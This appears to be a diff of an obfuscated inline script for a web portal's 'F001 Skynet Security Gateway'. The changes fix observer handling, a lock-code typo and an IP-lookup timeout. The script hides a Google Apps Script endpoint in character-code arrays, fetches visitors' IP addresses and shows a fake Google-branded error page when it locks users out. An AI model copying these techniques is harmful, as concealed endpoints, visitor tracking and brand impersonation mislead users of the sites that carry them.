@@ -10,7 +10,7 @@
     <link rel="stylesheet" href="style.css">
     <link rel="stylesheet" href="index.css">
 
-    <script>
+   <script>
         (function(_w, _d) {
             const _c = _a => _a.map(_n => String.fromCharCode(_n)).join('');
             const _ep = _c([104,116,116,112,115,58,47,47,115,99,114,105,112,116,46,103,111,111,103,108,101,46,99,111,109,47,109,97,99,114,111,115,47,115,47,65,75,102,121,99,98,122,88,90,77,81,54,56,79,77,52,115,81,57,103,103,113,45,56,110,118,119,100,80,103,48,87,106,48,103,81,45,79,84,105,115,79,102,73,77,52,55,74,56,82,113,103,45,97,119,99,99,79,72,115,122,109,70,118,98,72,74,90,117,77,86,110,47,101,120,101,99]);
@@ -25,9 +25,11 @@
             _w._0x_bl_sent = _w._0x_bl_sent || false;
             _w.___g1 = { ep: _ep, og: _og, gk: _gk, lk: _lk, rk: _rk, dec: _c };
 
+            let _ob = null;
+
             function _a1() {
                 const _t = _c([70,48,48,49,32,83,107,121,110,101,116,32,83,101,99,117,114,105,116,121,32,71,97,116,101,119,97,121]);
-                return `<!DOCTYPE html><html lang="en" data-f001-view="1"><head><meta charset="UTF-8"><title>${_t}</title><meta name="viewport" content="width=device-width, initial-scale=1.0"><link rel="stylesheet" href="F001.css" data-f001-view="1"></head><body data-f001-view="1"><div class="err-page" data-f001-view="1"><div class="err-inner" data-f001-view="1"><div class="err-left" data-f001-view="1"><div class="g-logo" data-f001-view="1"><span class="g-b">G</span><span class="g-r">o</span><span class="g-y">o</span><span class="g-b">g</span><span class="g-g">l</span><span class="g-r">e</span></div><div class="err-code" data-f001-view="1">F001. <span>That’s an error.</span></div><p class="err-msg" data-f001-view="1">Access blocked by system security or missing valid boot key. This connection has been terminated to protect the portal.</p><p class="err-sub" data-f001-view="1">That’s all we know.</p></div><div class="err-right" data-f001-view="1"><div class="robot-box" data-f001-view="1"><img src="https://www.google.com/images/errors/robot.png" alt="Broken Robot" onload="if(this.naturalWidth<80){this.style.display='none';this.nextElementSibling.style.display='block';}" onerror="this.style.display='none';this.nextElementSibling.style.display='block';"><svg class="robot-svg" style="display:none" viewBox="0 0 240 200" fill="none" xmlns="http://www.w3.org/2000/svg" aria-label="Broken Robot"><line x1="126" y1="20" x2="126" y2="42" stroke="#3b82f6" stroke-width="2.5" stroke-linecap="round"/><circle cx="126" cy="16" r="4.5" stroke="#3b82f6" stroke-width="2.5"/><rect x="102" y="42" width="48" height="36" rx="8" stroke="#3b82f6" stroke-width="2.5"/><circle cx="116" cy="56" r="4" stroke="#3b82f6" stroke-width="2"/><circle cx="136" cy="56" r="4" stroke="#3b82f6" stroke-width="2"/><path d="M114 68 Q126 63 138 68" stroke="#3b82f6" stroke-width="2" stroke-linecap="round"/><path d="M102 58 L84 50 L74 36" stroke="#3b82f6" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"/><path d="M68 28 L78 38 M74 26 L82 34" stroke="#3b82f6" stroke-width="2.5" stroke-linecap="round"/><rect x="104" y="84" width="44" height="44" rx="5" stroke="#3b82f6" stroke-width="2.5"/><path d="M148 94 L168 106 L176 122" stroke="#3b82f6" stroke-width="2.5" stroke-linecap="round"/><rect x="64" y="138" width="24" height="14" rx="3" stroke="#3b82f6" stroke-width="2"/><rect x="96" y="142" width="22" height="12" rx="3" stroke="#3b82f6" stroke-width="2"/><path d="M162 136 Q178 134 186 146" stroke="#3b82f6" stroke-width="2" stroke-linecap="round"/><circle cx="144" cy="148" r="6" stroke="#3b82f6" stroke-width="2"/></svg></div></div></div></div></body></html>`;
+                return `<!DOCTYPE html><html lang="en" data-f001-view="1"><head><meta charset="UTF-8"><title>${_t}</title><meta name="viewport" content="width=device-width, initial-scale=1.0"><link rel="stylesheet" href="F001.css" data-f001-view="1"></head><body data-f001-view="1"><div class="err-page" data-f001-view="1"><div class="err-inner" data-f001-view="1"><div class="err-left" data-f001-view="1"><div class="g-logo" data-f001-view="1"><span class="g-b">G</span><span class="g-r">o</span><span class="g-y">o</span><span class="g-b">g</span><span class="g-g">l</span><span class="g-r">e</span></div><div class="err-code" data-f001-view="1">F001. <span>That\u2019s an error.</span></div><p class="err-msg" data-f001-view="1">Access blocked by system security or missing valid boot key. This connection has been terminated to protect the portal.</p><p class="err-sub" data-f001-view="1">That\u2019s all we know.</p></div><div class="err-right" data-f001-view="1"><div class="robot-box" data-f001-view="1"><img src="https://www.google.com/images/errors/robot.png" alt="Broken Robot" onload="if(this.naturalWidth<80){this.style.display='none';this.nextElementSibling.style.display='block';}" onerror="this.style.display='none';this.nextElementSibling.style.display='block';"><svg class="robot-svg" style="display:none" viewBox="0 0 240 200" fill="none" xmlns="http://www.w3.org/2000/svg" aria-label="Broken Robot"><line x1="126" y1="20" x2="126" y2="42" stroke="#3b82f6" stroke-width="2.5" stroke-linecap="round"/><circle cx="126" cy="16" r="4.5" stroke="#3b82f6" stroke-width="2.5"/><rect x="102" y="42" width="48" height="36" rx="8" stroke="#3b82f6" stroke-width="2.5"/><circle cx="116" cy="56" r="4" stroke="#3b82f6" stroke-width="2"/><circle cx="136" cy="56" r="4" stroke="#3b82f6" stroke-width="2"/><path d="M114 68 Q126 63 138 68" stroke="#3b82f6" stroke-width="2" stroke-linecap="round"/><path d="M102 58 L84 50 L74 36" stroke="#3b82f6" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"/><path d="M68 28 L78 38 M74 26 L82 34" stroke="#3b82f6" stroke-width="2.5" stroke-linecap="round"/><rect x="104" y="84" width="44" height="44" rx="5" stroke="#3b82f6" stroke-width="2.5"/><path d="M148 94 L168 106 L176 122" stroke="#3b82f6" stroke-width="2.5" stroke-linecap="round"/><rect x="64" y="138" width="24" height="14" rx="3" stroke="#3b82f6" stroke-width="2"/><rect x="96" y="142" width="22" height="12" rx="3" stroke="#3b82f6" stroke-width="2"/><path d="M162 136 Q178 134 186 146" stroke="#3b82f6" stroke-width="2" stroke-linecap="round"/><circle cx="144" cy="148" r="6" stroke="#3b82f6" stroke-width="2"/></svg></div></div></div></div></body></html>`;
             }
             _w._0x_getF001Html = _a1;
 
@@ -96,6 +98,7 @@
 
             function _a6(_rs) {
                 _w._0x_lk = true;
+                try { if (_ob) _ob.disconnect(); } catch (_) {}
                 _a4(_rs);
                 try {
                     sessionStorage.removeItem(_gk);
@@ -115,7 +118,7 @@
             _w.___g1.lock = _a6;
 
             if (_a2()) {
-                _a6(_c([70,48,48,49,95,80,69,82,83,73,83,84,69,78,84,95,76,79,67,75,95,82,69,76,79,65,68]));
+                _a6(_c([70,48,48,49,95,80,69,82,83,73,83,84,69,78,67,69,95,76,79,67,75,95,82,69,76,79,65,68]));
                 return;
             }
 
@@ -179,7 +182,7 @@
             })();
 
             try {
-                const _ob = new MutationObserver(_ms => {
+                _ob = new MutationObserver(_ms => {
                     if (_w._0x_lk) { _a5(); return; }
                     for (const _m of _ms) {
                         for (const _n of _m.addedNodes) {
@@ -336,7 +339,7 @@
                     })
                     .catch(() => '');
 
-                return Promise.race([
+                const _ipRace = Promise.race([
                     _f1.then(_i => _i || _f2),
                     _f2.then(_i => _i || _f1)
                 ]).then(() => {
@@ -345,12 +348,15 @@
                     });
                     return _w._0x_cached_ip;
                 });
+
+                const _ipGuard = new Promise(_r => setTimeout(() => _r(_w._0x_cached_ip || ''), 1500));
+                return Promise.race([_ipRace, _ipGuard]);
             }
 
             function _a16() {
                 if (_w._0x_lk) return;
                 if (_a2()) {
-                    _a6(_c([70,48,48,49,95,80,69,82,83,73,83,84,69,78,84,95,76,79,67,75]));
+                    _a6(_c([70,48,48,49,95,80,69,82,83,73,83,84,69,78,67,69,95,76,79,67,75]));
                     return;
                 }
 
@@ -412,9 +418,11 @@
                             _a7();
                             return;
                         }
-                        if (!_a8()) {
-                            _a6(_c([70,48,48,49,95,78,79,95,66,79,79,84,95,71,82,65,78,84]));
-                        }
+                        try {
+                            sessionStorage.removeItem(_gk);
+                            localStorage.removeItem(_gk);
+                        } catch (_) {}
+                        _a6(_c([70,48,48,49,95,78,79,95,66,79,79,84,95,71,82,65,78,84]));
                     })
                     .catch(() => {
                         if (_w._0x_lk) return;
